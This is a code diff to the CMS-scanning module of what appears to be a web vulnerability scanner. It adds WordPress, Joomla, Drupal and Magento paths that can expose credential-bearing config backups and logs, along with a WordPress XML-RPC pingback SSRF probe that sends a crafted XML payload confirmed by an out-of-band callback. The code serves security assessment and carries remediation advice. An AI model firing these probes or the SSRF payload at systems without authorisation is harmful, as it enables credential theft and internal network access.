@@ -35,14 +35,20 @@ class CMSScannerModule(BaseModule):
         # 1. Detect CMS
         if "wp-content" in resp.text or "wp-includes" in resp.text:
             cms_detected = "WordPress"
-            match = re.search(r'name="generator" content="WordPress (.*?)"', resp.text)
+            # Real WP sites vary quote style ('...' vs "...") and sometimes
+            # self-close the meta tag — a double-quote-only regex missed
+            # every single-quoted generator tag (a large fraction in
+            # practice), silently losing version disclosure for them.
+            match = re.search(r'name=["\']generator["\']\s+content=["\']WordPress ([\d.]+)', resp.text, re.I)
             if match:
                 version = match.group(1)
         elif "Joomla" in resp.text or re.search(r'name="generator" content="Joomla', resp.text):
             cms_detected = "Joomla"
+        elif "Magento" in resp.text or "Mage.Cookies" in resp.text or "/skin/frontend/" in resp.text:
+            cms_detected = "Magento"
         elif "Drupal" in resp.text or "X-Drupal-Cache" in resp.headers:
             cms_detected = "Drupal"
-            match = re.search(r'name="Generator" content="Drupal (.*?) ', resp.text)
+            match = re.search(r'name=["\']Generator["\']\s+content=["\']Drupal ([\d.]+)', resp.text, re.I)
             if match:
                 version = match.group(1)
 
@@ -67,19 +73,36 @@ class CMSScannerModule(BaseModule):
         if cms_detected == "WordPress":
             paths_to_check = [
                 ("/wp-json/wp/v2/users", "User Enumeration API"),
-                ("/xmlrpc.php", "XML-RPC API (Brute Force/Pingback)")
+                ("/xmlrpc.php", "XML-RPC API (Brute Force/Pingback)"),
+                ("/wp-config.php.bak", "Config Backup"),
+                ("/wp-config.php~", "Config Backup"),
+                ("/wp-config.php.save", "Config Backup"),
+                ("/wp-content/debug.log", "Debug Log Exposed"),
+                ("/readme.html", "Version Disclosure"),
+                ("/wp-content/uploads/", "Uploads Directory Listing"),
             ]
             if shutil.which("wpscan"):
                  self.ui.info("💡 WPScan is installed! Run it for a deeper WordPress analysis.")
         elif cms_detected == "Joomla":
             paths_to_check = [
                 ("/configuration.php~", "Backup Configuration"),
-                ("/administrator/manifests/files/joomla.xml", "Joomla XML Manifest")
+                ("/configuration.php.bak", "Backup Configuration"),
+                ("/administrator/manifests/files/joomla.xml", "Joomla XML Manifest"),
+                ("/htaccess.txt", "htaccess Template Disclosure"),
             ]
         elif cms_detected == "Drupal":
             paths_to_check = [
                 ("/CHANGELOG.txt", "Changelog (Version Disclosure)"),
-                ("/core/install.php", "Install script")
+                ("/core/install.php", "Install script"),
+                ("/sites/default/settings.php.bak", "Settings Backup"),
+                ("/user/register", "User Registration Open"),
+            ]
+        elif cms_detected == "Magento":
+            paths_to_check = [
+                ("/app/etc/local.xml", "Local Config (Legacy — DB Credentials)"),
+                ("/app/etc/env.php", "Env Config (Magento 2 — DB Credentials)"),
+                ("/downloader/", "Magento Connect Downloader Exposed"),
+                ("/var/log/system.log", "System Log Exposed"),
             ]
 
         baseline = self.ctx.get("baseline_profile")
@@ -122,3 +145,76 @@ class CMSScannerModule(BaseModule):
                 self.ui.find("medium", f"CMS Path Exposed: {desc}", url)
             except Exception:
                 pass
+            time.sleep(self.delay)  # was missing entirely — this loop ignored --delay completely
+
+        # WordPress XML-RPC pingback SSRF — a textbook SSRF primitive baked
+        # into WP core itself (not a plugin bug), confirmed via OOB callback
+        # since the pingback verification response never reflects anything.
+        if cms_detected == "WordPress":
+            self._test_xmlrpc_pingback_ssrf(s)
+
+    def _test_xmlrpc_pingback_ssrf(self, s):
+        """WordPress's pingback.ping XML-RPC method makes the SERVER fetch
+        an attacker-supplied sourceURI to "verify" the pingback — a genuine
+        SSRF primitive, not a bug in a specific plugin. Confirmed the same
+        way as ssrf.py: an OOB callback proves the server made the request,
+        independent of anything in the (always generic) XML-RPC response."""
+        try:
+            from core.oast import OASTClient
+        except Exception:
+            return False
+
+        oast = OASTClient(self.ui)
+        if not oast.available:
+            return False
+        if not oast.start():
+            return False
+
+        found = False
+        try:
+            label, oob_url = oast.label_url()
+            xmlrpc_url = urllib.parse.urljoin(self.base_url, "/xmlrpc.php")
+            pingback_xml = (
+                '<?xml version="1.0"?>\n'
+                '<methodCall><methodName>pingback.ping</methodName><params>'
+                f'<param><value><string>{oob_url}</string></value></param>'
+                f'<param><value><string>{self.base_url}/</string></value></param>'
+                '</params></methodCall>'
+            )
+            try:
+                s.post(xmlrpc_url, data=pingback_xml, headers={"Content-Type": "text/xml"}, timeout=self.timeout)
+            except Exception:
+                pass
+
+            self.ui.info("Sent WordPress XML-RPC pingback SSRF probe — waiting for OOB callback...")
+            interactions = oast.poll(wait=12.0)
+        finally:
+            oast.stop()
+
+        for interaction in interactions:
+            if oast.interaction_label(interaction) == label:
+                self.db.add(
+                    title="WordPress XML-RPC Pingback SSRF (OOB-Confirmed)",
+                    severity="critical", url=xmlrpc_url, module=self.NAME,
+                    description=(
+                        "The XML-RPC pingback.ping method made the server issue an outbound "
+                        "request to a URL we control, confirmed via an out-of-band interactsh "
+                        "callback — a textbook SSRF built into WordPress core itself. Can be "
+                        "used to port-scan the internal network, reach cloud metadata "
+                        "endpoints, or attack internal-only services from the server's own "
+                        "network position."
+                    ),
+                    remediation=(
+                        "Disable the pingback.ping XML-RPC method (e.g. a plugin like "
+                        "'Disable XML-RPC Pingback', or block XML-RPC entirely if unused), or "
+                        "restrict outbound requests from the web server at the network level."
+                    ),
+                    cvss="8.6", confidence="CONFIRMED", confidence_score=97,
+                    validation_steps=["pingback_ping_sent", "oob_interaction_received"],
+                    evidence=[f"Protocol: {interaction.get('protocol', 'dns/http')}"],
+                )
+                self.ui.find("critical", "WordPress XML-RPC Pingback SSRF (OOB)", xmlrpc_url)
+                found = True
+                break
+
+        return found
